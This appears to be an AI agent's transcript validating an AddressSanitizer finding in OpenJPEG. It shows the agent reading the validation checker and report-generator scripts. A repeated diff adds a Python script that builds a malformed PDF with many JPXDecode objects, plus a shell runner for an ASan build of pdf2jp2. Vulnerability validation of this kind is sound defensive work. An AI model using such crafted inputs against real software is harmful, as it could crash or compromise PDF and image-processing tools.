++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+codex
+The report template records the supplied sanitizer path as a directory, so its SHA-256 is naturally `None`; I’m also recording the SHA-256 of the case-built `pdf2jp2_asan` executable that produced the confirming ASan evidence.
+exec
+/bin/bash -lc "sed -n '1,260p' /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+#!/usr/bin/env python3
+"""Check that a single sanitizer validation case has a final verdict."""
+
+from __future__ import annotations
+
+import argparse
+import json
+import re
+import sys
+from pathlib import Path
+from typing import Any
+
+
+CASE_SUBDIRS = ["workspace", "build", "pocs", "inputs", "runs", "reports", "artifacts", "tmp"]
+FINAL_STATUSES = {"confirmed", "unconfirmed", "ambiguous", "skipped", "blocked"}
+RUN_REQUIRED_STATUSES = {"confirmed", "unconfirmed", "ambiguous"}
+VALIDATION_MODES = {"library-harness", "executable-poc"}
+STATUS_RE = re.compile(
+    r"^\s*(?:[-*]\s*)?(?:\*\*)?(?:status|verdict)(?:\*\*)?\s*:\s*`?([A-Za-z0-9_.-]+)`?",
+    re.IGNORECASE | re.MULTILINE,
+)
+MODE_RE = re.compile(
+    r"^\s*(?:[-*]\s*)?(?:\*\*)?mode(?:\*\*)?\s*:\s*`?([A-Za-z0-9_.-]+)`?",
+    re.IGNORECASE | re.MULTILINE,
+)
+FIELD_RE_TEMPLATE = r"^\s*(?:[-*]\s*)?(?:\*\*)?{label}(?:\*\*)?\s*:\s*(.+?)\s*$"
+
+
+def die(message: str) -> None:
+    print(f"error: {message}", file=sys.stderr)
+    raise SystemExit(2)
+
+
+def read_json(path: Path) -> Any:
+    try:
+        return json.loads(path.read_text(encoding="utf-8"))
+    except json.JSONDecodeError as exc:
+        die(f"{path}: invalid JSON: {exc}")
+
+
+def normalize_token(value: str) -> str:
+    return value.strip().strip("`*_:.").lower()
+
+
+def extract(pattern: re.Pattern[str], text: str) -> str | None:
+    match = pattern.search(text)
+    return normalize_token(match.group(1)) if match else None
+
+
+def extract_field(report_text: str, label: str) -> str:
+    pattern = re.compile(FIELD_RE_TEMPLATE.format(label=re.escape(label)), re.IGNORECASE | re.MULTILINE)
+    match = pattern.search(report_text)
+    return match.group(1).strip() if match else ""
+
+
+def is_empty_field(value: str) -> bool:
+    normalized = value.strip().strip("`*_:.").lower()
+    return normalized in {"", "pending", "none", "n/a", "na", "not applicable", "无", "不适用"}
+
+
+def is_yes_field(value: str) -> bool:
+    normalized = value.strip().strip("`*_:.").lower()
+    return normalized in {"yes", "true", "y", "1", "used", "使用", "是", "有"}
+
+
+def pending_hits(report_text: str) -> list[dict[str, Any]]:
+    hits: list[dict[str, Any]] = []
+    for line_no, line in enumerate(report_text.splitlines(), 1):
+        if "pending" in line.lower():
+            hits.append({"line": line_no, "text": line[:240]})
+    return hits
+
+
+def run_jsons_for(out: Path) -> list[Path]:
+    return sorted((out / "runs").glob("*.run.json"))
+
+
+def load_run_jsons(paths: list[Path]) -> tuple[list[dict[str, Any]], list[str]]:
+    runs: list[dict[str, Any]] = []
+    errors: list[str] = []
+    for path in paths:
+        try:
+            data = json.loads(path.read_text(encoding="utf-8"))
+        except Exception as exc:
+            errors.append(f"{path}: cannot read run JSON: {exc}")
+            continue
+        if not isinstance(data, dict):
+            errors.append(f"{path}: run JSON is not an object")
+            continue
+        runs.append(data)
+    return runs, errors
+
+
+def has_sanitizer_detection(runs: list[dict[str, Any]]) -> bool:
+    for run in runs:
+        classification = run.get("classification", {})
+        if isinstance(classification, dict) and classification.get("sanitizer_detected"):
+            return True
+    return False
+
+
+def check_case(out: Path, args: argparse.Namespace) -> dict[str, Any]:
+    issues: list[str] = []
+    warnings: list[str] = []
+
+    if not out.is_dir():
+        return {"id": "", "status": None, "mode": None, "complete": False, "issues": [f"missing output directory: {out}"], "warnings": []}
+
+    for subdir in CASE_SUBDIRS:
+        path = out / subdir
+        if not path.is_dir():
+            issues.append(f"missing workspace subdirectory: {path}")
+
+    manifest_path = out / "manifest.json"
+    case_path = out / "case.json"
+    if not manifest_path.is_file():
+        issues.append(f"missing manifest: {manifest_path}")
+        manifest = {}
+    else:
+        manifest = read_json(manifest_path)
+
+    if not case_path.is_file():
+        issues.append(f"missing case metadata: {case_path}")
+        case_data = {}
+    else:
+        case_data = read_json(case_path)
+    record = case_data.get("record", {}) if isinstance(case_data, dict) else {}
+
+    report = out / "reports" / "case.md"
+    status: str | None = None
+    mode: str | None = None
+    harness_fields: dict[str, str] = {}
+    if not report.is_file():
+        issues.append(f"missing report: {report}")
+        report_text = ""
+    else:
+        report_text = report.read_text(encoding="utf-8", errors="replace")
+        status = extract(STATUS_RE, report_text)
+        mode = extract(MODE_RE, report_text)
+        harness_fields = {
+            "harness_used": extract_field(report_text, "Harness used"),
+            "harness_necessity": extract_field(report_text, "Harness necessity"),
+            "related_library": extract_field(report_text, "Related library"),
+            "related_library_entrypoint": extract_field(report_text, "Related library API/entrypoint"),
+            "harness_design_rationale": extract_field(report_text, "Harness design rationale"),
+            "harness_evidence_role": extract_field(report_text, "Harness evidence role"),
+        }
+
+        if not status:
+            issues.append(f"missing final Status/Verdict line in report: {report}")
+        elif status == "pending":
+            issues.append(f"report status is still pending: {report}")
+        elif status not in FINAL_STATUSES:
+            issues.append(f"report status {status!r} is not one of: {', '.join(sorted(FINAL_STATUSES))}")
+
+        if not mode:
+            issues.append(f"missing validation Mode line in report: {report}")
+        elif mode == "pending":
+            issues.append(f"validation mode is still pending: {report}")
+        elif mode not in VALIDATION_MODES:
+            issues.append(f"validation mode {mode!r} is not one of: {', '.join(sorted(VALIDATION_MODES))}")
+
+        harness_required = mode == "library-harness" or is_yes_field(harness_fields.get("harness_used", ""))
+        if harness_required:
+            required_harness_fields = [
+                "harness_necessity",
+                "related_library",
+                "related_library_entrypoint",
+                "harness_design_rationale",
+                "harness_evidence_role",
+            ]
+            for field in required_harness_fields:
+                if is_empty_field(harness_fields.get(field, "")):
+                    issues.append(f"harness report is missing required detail: {field}")
+
+        if not args.allow_pending_text:
+            hits = pending_hits(report_text)
+            if hits:
+                shown = "; ".join(f"line {hit['line']}: {hit['text']}" for hit in hits[:5])
+                suffix = "" if len(hits) <= 5 else f"; plus {len(hits) - 5} more"
+                issues.append(f"report still contains pending placeholder text: {shown}{suffix}")
+
+    run_paths = run_jsons_for(out)
+    runs, run_errors = load_run_jsons(run_paths)
+    issues.extend(run_errors)
+
+    if status in RUN_REQUIRED_STATUSES and not run_paths and not args.allow_external_evidence:
+        issues.append(f"status {status!r} requires at least one captured run JSON under {out / 'runs'}")
+
+    if status == "confirmed" and not args.allow_external_evidence and not has_sanitizer_detection(runs):
+        issues.append("confirmed report has no captured sanitizer-detected run JSON")
+
+    if args.require_runs_for_all and not run_paths:
+        issues.append(f"no captured run JSON under {out / 'runs'}")
+
+    if status in {"skipped", "blocked"} and not run_paths:
+        warnings.append(f"status {status!r} has no captured run; acceptable if the report explains why")
+
+    return {
+        "id": case_data.get("id", ""),
+        "file": record.get("file", ""),
+        "function": record.get("function", ""),
+        "type": record.get("type", ""),
+        "status": status,
+        "mode": mode,
+        "harness": harness_fields,
+        "complete": not issues,
+        "ok": not issues,
+        "issues": issues,
+        "warnings": warnings,
+        "out": str(out),
+        "report": str(report),
+        "zh_report": str(out / "summary.zh.md"),
+        "result_json": str(out / "result.json"),
+        "run_count": len(run_paths),
+        "sanitizer_detected": has_sanitizer_detection(runs),
+        "binary": manifest.get("binary", ""),
+        "repo": manifest.get("repo", ""),
+        "repo_commit": manifest.get("repo_commit", ""),
+    }
+
+
+def print_text(result: dict[str, Any]) -> None:
+    marker = "PASS" if result["complete"] else "FAIL"
+    print(f"Completion check: {marker}")
+    print(f"Case: {result.get('id') or '<unknown>'}")
+    print(f"Status: {result.get('status') or 'missing'}")
+    print(f"Validation mode: {result.get('mode') or 'missing'}")
+    print(f"Runs: {result.get('run_count', 0)}")
+    print()
+    for issue in result.get("issues", []):
+        print(f"- {issue}")
+    for warning in result.get("warnings", []):
+        print(f"- warning: {warning}")
+
+
+def check_zh_report(out: Path, args: argparse.Namespace, result: dict[str, Any]) -> None:
+    summary_path = Path(args.zh_report).resolve() if args.zh_report else out / "summary.zh.md"
+    issues: list[str] = []
+    if not summary_path.is_file():
+        issues.append(f"missing Chinese report: {summary_path}")
+    elif summary_path.stat().st_size == 0:
+        issues.append(f"Chinese report is empty: {summary_path}")
+    else:
+        summary_text = summary_path.read_text(encoding="utf-8", errors="replace")
+        for term in ["验证结论", "成功验证", "未成功验证"]:
+            if term not in summary_text:
+                issues.append(f"Chinese report missing required term: {term}")
+        harness = result.get("harness", {})
+        harness_used = harness.get("harness_used", "") if isinstance(harness, dict) else ""
+        if result.get("mode") == "library-harness" or is_yes_field(str(harness_used)):
+            for term in ["Harness 说明", "为什么必须使用 harness", "关联 lib/library", "为什么这样写 harness"]:
+                if term not in summary_text:
+                    issues.append(f"Chinese report missing required harness term: {term}")
+    if issues:
+        result["complete"] = False
+        result["ok"] = False
+        result.setdefault("issues", []).extend(issues)
+
+
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+codex
+The completion checker is mostly structural: it needs final `Status` and `Mode` lines, no `pending` placeholders, and captured sanitizer run JSON for confirmed cases. I’m writing the report in that shape so the gate can produce `result.json` cleanly.
+exec
+/bin/bash -lc "sed -n '260,520p' /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+
+def cmd_check(args: argparse.Namespace) -> int:
+    out = Path(args.out).resolve()
+    result = check_case(out, args)
+    if args.require_zh_report:
+        check_zh_report(out, args, result)
+
+    if not result.get("complete"):
+        result["ok"] = False
+
+    result_path = Path(args.result_json).resolve() if args.result_json else out / "result.json"
+    result_path.parent.mkdir(parents=True, exist_ok=True)
+    result["result_json"] = str(result_path)
+    result_path.write_text(json.dumps(result, indent=2, sort_keys=True) + "\n", encoding="utf-8")
+
+    if args.json:
+        print(json.dumps(result, indent=2, sort_keys=True))
+    else:
+        print_text(result)
+    return 0 if result["complete"] else 1
+
+
+def build_parser() -> argparse.ArgumentParser:
+    parser = argparse.ArgumentParser(description=__doc__)
+    parser.add_argument("--out", required=True, help="single-case output directory created by validate_case.py init")
+    parser.add_argument("--allow-pending-text", action="store_true", help="allow the word 'pending' to remain in report text after the final verdict")
+    parser.add_argument("--allow-external-evidence", action="store_true", help="do not require captured run JSON or sanitizer detection for final report statuses")
+    parser.add_argument("--require-runs-for-all", action="store_true", help="require at least one captured run JSON even for skipped or blocked cases")
+    parser.add_argument("--require-zh-report", action="store_true", help="also require the Chinese report summary.zh.md")
+    parser.add_argument("--zh-report", default="", help="path to the Chinese report; defaults to OUT/summary.zh.md")
+    parser.add_argument("--result-json", default="", help="path to machine-readable result JSON; defaults to OUT/result.json")
+    parser.add_argument("--json", action="store_true", help="emit machine-readable JSON")
+    return parser
+
+
+def main(argv: list[str] | None = None) -> int:
+    parser = build_parser()
+    args = parser.parse_args(argv)
+    return cmd_check(args)
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+codex
+I’m also checking the Chinese-report generator before using it, because it requires specific phrases and may derive content from the English report rather than doing a semantic rewrite.
+exec
+/bin/bash -lc "sed -n '1,260p' /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/generate_zh_report.py" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+#!/usr/bin/env python3
+"""Generate a Chinese report for one sanitizer validation case."""
+
+from __future__ import annotations
+
+import argparse
+import datetime as dt
+import json
+import re
+import sys
+from pathlib import Path
+from typing import Any
+
+import check_completion
+
+
+STATUS_LABELS = {
+    "confirmed": "成功验证",
+    "unconfirmed": "未成功验证",
+    "ambiguous": "证据不明确",
+    "skipped": "已跳过",
+    "blocked": "阻塞",
+    None: "未完成",
+}
+
+
+def die(message: str) -> None:
+    print(f"error: {message}", file=sys.stderr)
+    raise SystemExit(2)
+
+
+def read_json(path: Path) -> Any:
+    try:
+        return json.loads(path.read_text(encoding="utf-8"))
+    except json.JSONDecodeError as exc:
+        die(f"{path}: invalid JSON: {exc}")
+
+
+def md_cell(value: Any) -> str:
+    text = "" if value is None else str(value)
+    text = text.replace("\n", " ").replace("\r", " ").replace("|", "\\|")
+    return text.strip() or "-"
+
+
+def relative_link(base: Path, target: Path) -> str:
+    try:
+        return target.resolve().relative_to(base.resolve()).as_posix()
+    except ValueError:
+        return str(target)
+
+
+def first_matching_line(text: str, labels: list[str]) -> str:
+    label_pattern = "|".join(re.escape(label) for label in labels)
+    pattern = re.compile(rf"^\s*(?:[-*]\s*)?(?:{label_pattern})\s*[:：]\s*(.+?)\s*$", re.I | re.M)
+    match = pattern.search(text)
+    return match.group(1).strip() if match else ""
+
+
+def field_value(text: str, label: str) -> str:
+    return first_matching_line(text, [label]).strip()
+
+
+def present_or_unknown(value: str) -> str:
+    value = value.strip()
+    if not value or value.lower().strip("`*_:.") in {"pending", "none", "n/a", "na"}:
+        return "未填写"
+    return value
+
+
+def yes_like(value: str) -> bool:
+    return value.strip().strip("`*_:.").lower() in {"yes", "true", "y", "1", "used", "使用", "是", "有"}
+
+
+def section_excerpt(text: str, heading: str, max_chars: int = 220) -> str:
+    pattern = re.compile(rf"^##\s+{re.escape(heading)}\s*$", re.I | re.M)
+    match = pattern.search(text)
+    if not match:
+        return ""
+    rest = text[match.end() :]
+    next_heading = re.search(r"^##\s+", rest, re.M)
+    section = rest[: next_heading.start()] if next_heading else rest
+    lines = [line.strip("-* \t") for line in section.splitlines() if line.strip()]
+    return "；".join(lines)[:max_chars]
+
+
+def report_reason(report_text: str) -> str:
+    return (
+        first_matching_line(report_text, ["Reason", "原因"])
+        or section_excerpt(report_text, "Reasoning")
+        or section_excerpt(report_text, "Limitations")
+        or "未填写原因"
+    )
+
+
+def load_runs(out: Path) -> list[dict[str, Any]]:
+    runs: list[dict[str, Any]] = []
+    for path in sorted((out / "runs").glob("*.run.json")):
+        try:
+            data = json.loads(path.read_text(encoding="utf-8"))
+        except Exception:
+            continue
+        if isinstance(data, dict):
+            data["_path"] = str(path)
+            runs.append(data)
+    return runs
+
+
+def sanitizer_evidence(runs: list[dict[str, Any]]) -> str:
+    found: list[str] = []
+    for run in runs:
+        classification = run.get("classification", {})
+        if not isinstance(classification, dict):
+            continue
+        for item in classification.get("findings", []):
+            if not isinstance(item, dict):
+                continue
+            sanitizer = item.get("sanitizer", "")
+            detail = item.get("detail", "")
+            if not detail or detail == sanitizer:
+                continue
+            text = f"{sanitizer}: {detail}".strip(": ")
+            if text and text not in found:
+                found.append(text)
+        if not found:
+            for sanitizer in classification.get("sanitizers", []):
+                if sanitizer and sanitizer not in found:
+                    found.append(str(sanitizer))
+    return "；".join(found[:4]) or "无"
+
+
+def generate_report(out: Path, output: Path, allow_incomplete: bool) -> str:
+    manifest_path = out / "manifest.json"
+    case_path = out / "case.json"
+    report_path = out / "reports" / "case.md"
+    if not manifest_path.is_file():
+        die(f"missing manifest: {manifest_path}")
+    if not case_path.is_file():
+        die(f"missing case metadata: {case_path}")
+
+    check_args = argparse.Namespace(
+        allow_pending_text=False,
+        allow_external_evidence=False,
+        require_runs_for_all=False,
+    )
+    result = check_completion.check_case(out, check_args)
+    if not result.get("complete") and not allow_incomplete:
+        issues = "；".join(str(issue) for issue in result.get("issues", []))
+        die(f"completion gate failed; finish the English report first or pass --allow-incomplete: {issues}")
+
+    manifest = read_json(manifest_path)
+    case_data = read_json(case_path)
+    record = case_data.get("record", {})
+    report_text = report_path.read_text(encoding="utf-8", errors="replace") if report_path.is_file() else ""
+    runs = load_runs(out)
+    status = result.get("status")
+    mode = result.get("mode")
+    status_label = STATUS_LABELS.get(status, status or "未完成")
+    success_line = "成功验证" if status == "confirmed" else "未成功验证"
+    generated = dt.datetime.now(dt.timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+
+    lines = [
+        "# Sanitizer 漏洞验证报告",
+        "",
+        f"- 生成时间: {generated}",
+        f"- 输出目录: `{out}`",
+        "",
+        "## 验证结论",
+        "",
+        f"- 结论: **{success_line}**",
+        f"- 状态: `{status_label}`",
+        f"- 验证模式: `{mode or '未填写'}`",
+        f"- Sanitizer 证据: {sanitizer_evidence(runs)}",
+        f"- 运行次数: {len(runs)}",
+        f"- 原因: {report_reason(report_text)}",
+        "",
+        "## 目标信息",
+        "",
+        f"- 仓库: `{manifest.get('repo', '')}`",
+        f"- Commit: `{manifest.get('repo_commit', '')}`",
+        f"- 初始化时工作区有未提交变更: `{manifest.get('repo_dirty', '')}`",
+        f"- Sanitizer 二进制: `{manifest.get('binary', '')}`",
+        f"- 二进制 SHA-256: `{manifest.get('binary_sha256', '')}`",
+        f"- 记录来源: `{manifest.get('record_source', '')}`",
+        f"- 记录来源类型: `{manifest.get('record_source_type', '')}`",
+        "",
+        "## Case 信息",
+        "",
+        f"- ID: `{record.get('id', '')}`",
+        f"- 文件: `{record.get('file', '')}`",
+        f"- 函数: `{record.get('function', '')}`",
+        f"- 类型: `{record.get('type', '')}`",
+        f"- 说明: {record.get('description') or record.get('notes') or '无'}",
+        "",
+    ]
+
+    harness_used = field_value(report_text, "Harness used")
+    if mode == "library-harness" or yes_like(harness_used):
+        lines.extend(
+            [
+                "## Harness 说明",
+                "",
+                f"- 是否使用自编 harness: {present_or_unknown(harness_used)}",
+                f"- 为什么必须使用 harness: {present_or_unknown(field_value(report_text, 'Harness necessity'))}",
+                f"- 关联 lib/library: {present_or_unknown(field_value(report_text, 'Related library'))}",
+                f"- 关联 API/入口点: {present_or_unknown(field_value(report_text, 'Related library API/entrypoint'))}",
+                f"- 为什么这样写 harness: {present_or_unknown(field_value(report_text, 'Harness design rationale'))}",
+                f"- Harness 证据角色: {present_or_unknown(field_value(report_text, 'Harness evidence role'))}",
+                "",
+            ]
+        )
+
+    lines.extend(
+        [
+            "## 运行与证据",
+            "",
+            "| 序号 | Exit code | Sanitizer | stdout | stderr | run JSON |",
+            "| ---: | ---: | --- | --- | --- | --- |",
+        ]
+    )
+
+    if runs:
+        for idx, run in enumerate(runs, 1):
+            classification = run.get("classification", {})
+            sanitizer = ", ".join(classification.get("sanitizers", [])) if isinstance(classification, dict) else ""
+            stdout = relative_link(out, Path(run.get("stdout", ""))) if run.get("stdout") else ""
+            stderr = relative_link(out, Path(run.get("stderr", ""))) if run.get("stderr") else ""
+            run_json = relative_link(out, Path(run.get("_path", ""))) if run.get("_path") else ""
+            lines.append(
+                f"| {idx} | {md_cell(run.get('exit_code'))} | {md_cell(sanitizer or '无')} | "
+                f"[stdout]({md_cell(stdout)}) | [stderr]({md_cell(stderr)}) | [json]({md_cell(run_json)}) |"
+            )
+    else:
+        lines.append("| - | - | - | - | - | - |")
+
+    lines.extend(
+        [
+            "",
+            "## 报告链接",
+            "",
+            f"- 英文详细报告: [reports/case.md]({relative_link(out, report_path)})",
+            f"- 机器可读结果: [result.json]({relative_link(out, out / 'result.json')})",
+            "",
+            "## 状态说明",
+            "",
+            "- `成功验证` 表示 PoC 触发了 sanitizer 诊断，并且证据能关联到目标文件、目标函数或直接调用链。",
+            "- `未成功验证` 表示没有得到可确认该 case 的 sanitizer 证据。",
+            "- `证据不明确` 表示 sanitizer 触发点与该 case 的关系不足以确认。",
+            "- `已跳过` 表示该 case 不适合当前 sanitizer 验证或缺少必要 instrumentation。",
+            "- `阻塞` 表示环境、构建、输入格式或依赖问题阻止了验证。",
+        ]
+    )
+
+    output.parent.mkdir(parents=True, exist_ok=True)
+    output.write_text("\n".join(lines) + "\n", encoding="utf-8")
+    return str(output)
+
+
+def build_parser() -> argparse.ArgumentParser:
+    parser = argparse.ArgumentParser(description=__doc__)
+    parser.add_argument("--out", required=True, help="single-case output directory created by validate_case.py init")
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+codex
+The generator will build `summary.zh.md` after the English report passes, and it will include the required Chinese conclusion terms automatically. I’m proceeding with the English report edit.
+exec
+/bin/bash -lc "sed -n '260,420p' /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/generate_zh_report.py" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+    parser.add_argument("--out", required=True, help="single-case output directory created by validate_case.py init")
+    parser.add_argument("--output", default="", help="output Markdown path; defaults to OUT/summary.zh.md")
+    parser.add_argument("--allow-incomplete", action="store_true", help="generate a draft report even when completion checks fail")
+    return parser
+
+
+def main(argv: list[str] | None = None) -> int:
+    parser = build_parser()
+    args = parser.parse_args(argv)
+    out = Path(args.out).resolve()
+    output = Path(args.output).resolve() if args.output else out / "summary.zh.md"
+    print(generate_report(out, output, args.allow_incomplete))
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
++#!/bin/sh
++set -eu
++
++case_dir="$(CDPATH= cd -- "$(dirname -- "$0")/.." && pwd)"
++"$case_dir/build/pdf2jp2_asan" "$case_dir/inputs/many_jpxdecode.pdf"
+
+codex
+I’m replacing the template wholesale rather than patching individual fields, because the final report needs consistent evidence, limitations, and validation-mode wording.
+apply patch
+patch: completed
+/home/kery-qi/yf/openjpeg/row-validation-output/case-004/reports/case.md
+diff --git a/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+new file mode 100644
+index 0000000000000000000000000000000000000000..e9ace0835c3f0c05d9282cd1aa15f94064b40505
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/make_many_jpxdecode_pdf.py
+@@ -0,0 +1,26 @@
++#!/usr/bin/env python3
++from pathlib import Path
++
++OUT = Path(__file__).resolve().parents[1] / "inputs" / "many_jpxdecode.pdf"
++CHUNK = 4087
++COUNT = 33
++
++
++def main() -> None:
++    OUT.parent.mkdir(parents=True, exist_ok=True)
++    with OUT.open("wb") as f:
++        f.write(b"%PDF-1.4\n")
++        for i in range(COUNT):
++            marker = (
++                f"obj{i}<</Subtype/Image/Filter/JPXDecode]/Length  1/"
++                "Width 1/BitsPerComponent 8/Height 1>>stream\nA\nendstream\n"
++            ).encode("ascii")
++            f.write(marker)
++            if len(marker) < CHUNK:
++                f.write(b" " * (CHUNK - len(marker)))
++        f.write(b"%%EOF\n")
++    print(OUT)
++
++
++if __name__ == "__main__":
++    main()
+diff --git a/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..1fbb07e1de2b2664496bb2766212dde2174fecb4
+--- /dev/null
++++ b/row-validation-output/case-004/pocs/run_pdf2jp2_poc.sh
+@@ -0,0 +1,5 @@
